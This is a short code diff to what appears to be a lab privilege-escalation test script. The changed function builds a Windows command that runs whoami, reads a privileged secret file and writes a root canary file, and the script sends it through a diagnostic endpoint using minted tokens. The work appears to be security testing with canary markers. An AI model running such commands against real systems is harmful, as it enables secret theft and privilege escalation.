@@ -342,13 +342,14 @@ def unix_canary_cmd(marker):
     )
 
 
-def windows_canary_cmd(marker_name):
-    # Concatenation (not %-formatting): Windows environment references use %VAR%.
+def windows_canary_cmd(secret_path, out_dir, marker_name):
+    # Literal lab paths: no cmd %VAR% expansion is required in the diagnostic command.
+    marker = out_dir.rstrip("\\") + "\\" + marker_name
     return (
         "echo WHOAMI_BEGIN & whoami & echo WHOAMI_END & echo SECRET_BEGIN & "
-        "type \"%EOP034_PRIV_SECRET%\" 2>&1 & echo SECRET_END & "
-        "echo EOP034-R2-ROOT-MARKER> \"%EOP034_PRIV_OUT%\\" + marker_name + "\" 2>nul & "
-        "if exist \"%EOP034_PRIV_OUT%\\" + marker_name + "\" (echo WRITE_OK) else (echo WRITE_DENIED)"
+        "type \"" + secret_path + "\" 2>&1 & echo SECRET_END & "
+        "echo EOP034-R2-ROOT-MARKER> \"" + marker + "\" 2>nul & "
+        "if exist \"" + marker + "\" (echo WRITE_OK) else (echo WRITE_DENIED)"
     )
 
 
@@ -699,7 +700,7 @@ def main():
                         owner_token_for_persistence = minted["token"]
                     attack["token_samples"].append(minted["token"][:12] + "...")
 
-                cmd = (windows_canary_cmd(marker_name) if args.os == "windows" else unix_canary_cmd(marker_name))
+                cmd = (windows_canary_cmd(args.priv_secret, args.priv_out, marker_name) if args.os == "windows" else unix_canary_cmd(marker_name))
                 dst, dj = diag(c, cmd)
                 if dst == 200:
                     attack["diag_200"] += 1
